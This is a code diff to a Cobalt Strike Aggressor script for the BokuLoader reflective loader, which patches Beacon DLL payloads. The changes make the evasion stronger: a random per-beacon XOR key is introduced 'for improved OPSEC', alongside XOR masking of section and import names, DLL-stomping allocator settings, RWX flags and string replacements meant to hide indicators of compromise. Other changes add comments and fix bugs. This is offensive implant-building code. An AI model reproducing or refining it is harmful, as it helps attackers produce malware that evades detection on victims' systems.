@@ -365,7 +365,7 @@ sub setEgg{
 	$beacon_dll = $1;
 	$Egg_p1 = 0xACDC;
 	$Egg_p2 = 0xB0C0;
-	$Offset = 0x50;
+	$Offset = 0x50;  # Egg marker offset in PE header
 
 	#Write Egg
 	$index_egg  = $Offset;
@@ -459,13 +459,13 @@ sub setupAllocatorMethod {
 	$allocator  = $2;
 	$module_x64 = $3;
 	$allocator_code = 0;
-	$allocator_code_offset = 64;
+	$allocator_code_offset = 64;  # Offset 0x40 in beacon header - allocator code flag
 	
 	# If the module_x64 string is set to a DLL, then use this allocator 
 	if ($module_x64 ne "") {
 		println("[+] Allocator method set to: Module DLL Stomp");
 		println("[+] Writing DLL UTF8 name string $module_x64 to beacon header at +0x44");
-		# 68 = 0x44 ; write string here same as Cobalt Strike does
+		# Offset 0x44 (68 decimal) in beacon header - module name for DLL stomping
 		$beacon_dll = pe_set_stringz($beacon_dll, 68, $module_x64);
 		# Check that the string was written
 		$modstrchk    = getStringFromOffset($beacon_dll, 68);
@@ -495,14 +495,16 @@ sub setupAllocatorMethod {
 
 
 # 	$temp_dll = setupAllocatorMethod($temp_dll,$allocator,$module_x64);
+# Writes obfuscation flag and XOR key to beacon header
+# $xor_key parameter is now randomly generated for each beacon (1-255)
 sub setup_obfuscate_xor_key {
 	local('$beacon_dll $allocator $module_x64 $allocator_code $allocator_code_offset');
 	local('@Bytes $Byte $index $x $modstrchk');
 	$beacon_dll = $1;
 	$obfuscate  = $2;
-	$xor_key    = $3;
-	# Write XOR Key to OEM Identifier at DOS Header+0x24 
-	$offset     = 36; 
+	$xor_key    = $3;  # Receives random XOR key from generate_my_dll
+	# Write XOR Key to OEM Identifier at DOS Header+0x24 (36 decimal)
+	$offset     = 36;  # DOS Header e_oemid field - repurposed for obfuscate flag and XOR key 
 	$flag       = 0;
 
 	
@@ -700,7 +702,7 @@ sub getSectionRawVsVirtualOffset{
 		#println("|__ Discovered RVA 0x".uc(formatNumber($relative_virtual_address, 16))." in .data section");
 		$rawVsVirtualDiff = $dataDiff;
 
-	}else if(($pdataVA <= $relative_virtual_address) && ($relative_virtual_address < $rdataVA)){
+	}else if(($pdataVA <= $relative_virtual_address) && ($relative_virtual_address < $relocVA)){
 		#println("|__ Discovered RVA 0x".uc(formatNumber($relative_virtual_address, 16))." in .pdata section");
 		$rawVsVirtualDiff = $pdataDiff;
 	}else{
@@ -777,7 +779,7 @@ sub setupUseRWX{
 	# OptionalHeader + 0x34 = OptionalHeader.Win32VersionValue. Seems unused by CS so we will put the useRWX flag there
 	@OptionalHeader_location_A  = values(%pemap, @("header.Optional.<location>"));
 	$OptionalHeader_location       = @OptionalHeader_location_A[0];
-	# DWORD       Win32VersionValue;
+	# DWORD Win32VersionValue at offset 0x34 in OptionalHeader (unused by CS, repurposed for useRWX flag)
 	$Win32Version_location = $OptionalHeader_location + 0x34;
 	println("[+] OptionalHeader.Win32VersionValue location 0x".uc(formatNumber($Win32Version_location, 16)));
 	if ($use_rwx_flag eq "true"){
@@ -826,7 +828,7 @@ sub setChecksum{
 	# OptionalHeader + 0x40 = OptionalHeader.Checksum
 	@OptionalHeader_location_A  = values(%pemap, @("header.Optional.<location>"));
 	$OptionalHeader_location       = @OptionalHeader_location_A[0];
-	# DWORD       CheckSum;
+	# DWORD CheckSum at offset 0x40 in OptionalHeader
 	$Checksum_location = $OptionalHeader_location + 0x40;
 	println("[+] OptionalHeader.Checksum location 0x".uc(formatNumber($Checksum_location, 16)));
 	if ($checksum != 0){
@@ -850,7 +852,7 @@ sub boku_pe_customPE{
 
 
 sub boku_pe_customMZ{
-	local('$PEval');
+	local('$temp_dll $MZval');
 	$temp_dll = $1;
 	$MZval    = $2;
 
@@ -858,39 +860,13 @@ sub boku_pe_customMZ{
 	return $temp_dll;
 }
 
-sub boku_pe_MZ_from_C2Profile{
-	$temp_beacon_dll  = $1;
-	$magic_mz         = $2;
-
-	$mz_len           = strlen($magic_mz);
-	if ($magic_mz ne ""){
-		if ($mz_len != 4)
-		{
-			warn("Error: MZ value must be 4 chars of nop instructions! MZ header modification not applied.")
-		}else
-		{
-			$temp_dll = pe_set_string($temp_dll, 0, $magic_mz);
-			for ($x = 0; $x < $mz_len; $x++)
-			{
-				@mz_4b_array[$x] = byteAt($magic_mz, $x);
-			}
-			println("[+] Check that the first 4 byte char of nops from C2 profile are correct: ");
-			print("CHECK > ");
-			for ($x = 0; $x < $mz_len; $x++)
-			{
-				print(uc(formatNumber(@mz_4b_array[$x], 16))." ");
-			}
-			println("");
-			printByteDump($temp_dll,18,0);
-		}
-	}
-}
+# Removed redundant boku_pe_MZ_from_C2Profile function - logic already exists in generate_my_dll
 
 sub generate_my_dll {
 	
 	local('$profile $handle $data $loader $temp_dll $userwx $obfuscate $sleep_mask $stomppe $name');
 	local('$prepend $magic_mz $smartinject $image_size_x64 $module_x64 $entry_point $xorKey');
-	local('$rich_header $checksum $compile_time $appended $magic_pe $DLL_name $isPivot');
+	local('$rich_header $checksum $compile_time $magic_pe $DLL_name $isPivot');
 
 	if ($3 eq "x86")
 	{
@@ -929,13 +905,18 @@ sub generate_my_dll {
 	$name = $name .".x64.o";
 	warn("loading: " . $name);
 
-	$handle = openf(script_resource($name));
+	$handle = openf(script_resource("build/dist/" . $name));
+	if ($handle is $null) {
+		warn("Error: Cannot open BokuLoader object file at build/dist/" . $name);
+		warn("Make sure BokuLoader.x64.o exists in the build/dist/ directory relative to this CNA script.");
+		return $null;
+	}
 	$data   = readb($handle, -1);
 	closef($handle);
 
 	warn("Loaded Length: " . strlen($data));
 	if (strlen($data) eq 0) {
-		warn("Error loading reflective loader object file.");
+		warn("Error: Reflective loader object file is empty or could not be read.");
 		return $null;
 	}
 
@@ -970,37 +951,45 @@ sub generate_my_dll {
 	println("|__ compile_time     : ".$compile_time);
 	println("|__ name             : ".$DLL_name);
 
-	## handle rich_pe_header from C2 profile
-	# These rich_header options change the position of the File_Header and Optional_Header
-	# %pemap before and after these commands will be different. Don't rely on old %pemap values for mods.
-	# Disabled for now. Need to test stability more.
-	# <DEFAULT> = rich_header if not set in C2 profile
-	#if (($rich_header eq "<DEFAULT>") || ($rich_header eq "")){
-	#	$temp_dll = pe_remove_rich_header($temp_dll);
-	#}else{
-	#	$temp_dll = pe_insert_rich_header($temp_dll, $rich_header);
-	#}
+	# ============================================================================
+	# DISABLED FEATURE: Rich PE Header Modification
+	# ============================================================================
+	# These rich_header options change the position of File_Header and Optional_Header.
+	# %pemap values become invalid after these commands are executed.
+	# Status: Disabled - needs stability testing before production use.
+	# Uncomment below to enable (at your own risk):
+	# ----------------------------------------------------------------------------
+	# if (($rich_header eq "<DEFAULT>") || ($rich_header eq "")){
+	# 	$temp_dll = pe_remove_rich_header($temp_dll);
+	# }else{
+	# 	$temp_dll = pe_insert_rich_header($temp_dll, $rich_header);
+	# }
+	# ============================================================================
 	
 	# Now we should be good with optional_header values in the %pemap
 	my_dump_my_pe($temp_dll);
 	%pemap = pedump($temp_dll);
 	
-	## Set compile time from C2 profile 
-	# Disabled for now. Need to test stability more.
-	#$temp_dll = pe_set_compile_time_with_string($temp_dll, $compile_time);
-
-	
-	## Change Exported name of the Beacon DLL
-	#if ($DLL_name ne ""){
-	#	$temp_dll = setExportDllName($temp_dll,%pemap,$DLL_name);
-	#}
-
-	## Set checksum from C2 profile
-	#$temp_dll = setChecksum($temp_dll,%pemap,$checksum);
-
-	## Zero out the Export Directory 
-	#  working. Uncomment to use.
-	#$temp_dll = nullExportDirectory($temp_dll);
+	# ============================================================================
+	# DISABLED FEATURES: Various PE modifications
+	# ============================================================================
+	# Status: Disabled - need stability testing
+	# Uncomment individual features below to enable (at your own risk):
+	# ----------------------------------------------------------------------------
+	# Set compile time from C2 profile:
+	# $temp_dll = pe_set_compile_time_with_string($temp_dll, $compile_time);
+	#
+	# Change Exported DLL name:
+	# if ($DLL_name ne ""){
+	# 	$temp_dll = setExportDllName($temp_dll,%pemap,$DLL_name);
+	# }
+	#
+	# Set PE checksum:
+	# $temp_dll = setChecksum($temp_dll,%pemap,$checksum);
+	#
+	# Zero out Export Directory (working, but optional):
+	# $temp_dll = nullExportDirectory($temp_dll);
+	# ============================================================================
 
 	# Handle useRWX 
 	$temp_dll = setupUseRWX($temp_dll,%pemap,$userwx);
@@ -1014,7 +1003,13 @@ sub generate_my_dll {
 	# setup virtual beacon dll allocator. DLL stomp, heap alloc, virtual alloc, mapped
 	$temp_dll = setupAllocatorMethod($temp_dll,$allocator,$module_x64);
 
-	$xorKey = 0xBC;
+	# XOR key for obfuscation - RANDOMIZED for each beacon generation
+	# Generates a random byte value (1-255) to ensure unique obfuscation per payload
+	# Avoiding 0x00 as it would result in no obfuscation
+	$xorKey = int(rand() * 254) + 1;  # Random value between 1 and 255
+	println("[+] Generated random XOR key: 0x".uc(formatNumber($xorKey, 16))." (".$xorKey." decimal)");
+	println("|__ Each beacon generation uses a unique XOR key for improved OPSEC");
+	
 	$temp_dll = setup_obfuscate_xor_key($temp_dll,$obfuscate,$xorKey);
 	if ($obfuscate eq "true") {
 		println("## Obfuscating section names, DLL import names, and DLL import entry names with XOR key: ".uc(formatNumber($xorKey, 16)));
@@ -1025,15 +1020,29 @@ sub generate_my_dll {
 		}
 		$temp_dll = boku_pe_mask_SectionNames($temp_dll, $xorKey);
 	} 
-	# honor C2 malleable PE modifications in C2 profile
-	# Disabled because the obfuscate breaks it and it won't be applied 
-#	$temp_dll = setup_transformations($temp_dll,$3);
-#	$temp_dll = setup_strings($temp_dll);
-
-#	$temp_dll = setEgg($temp_dll);
-#	$temp_dll = boku_pe_mask($temp_dll); # Currrently causes issue if prepend transform is in C2 profile. Causes wrong bytes to be overwritten due to offset change
+	
+	# ============================================================================
+	# DISABLED FEATURES: Additional transformations
+	# ============================================================================
+	# Status: Disabled - conflicts with obfuscate feature or causes offset issues
+	# WARNING: Do not enable these without extensive testing
+	# ----------------------------------------------------------------------------
+	# C2 profile transformations (conflicts with obfuscate):
+	# $temp_dll = setup_transformations($temp_dll,$3);
+	# $temp_dll = setup_strings($temp_dll);
+	#
+	# Egg marker (optional):
+	# $temp_dll = setEgg($temp_dll);
+	#
+	# PE masking (causes issues with prepend transform):
+	# $temp_dll = boku_pe_mask($temp_dll);
+	#
+	# Prepend bytes (disabled):
+	# $temp_dll = prependBytes($temp_dll);
+	# ============================================================================
+	
+	# Apply string replacements to hide common IOCs
 	$temp_dll = boku_strrep($temp_dll);
-#	$temp_dll = prependBytes($temp_dll);
 
 	# MZ Header
 	println("[+] Attempting to modify MZ header to 4 byte char of nops from C2 profile: ".$magic_mz);
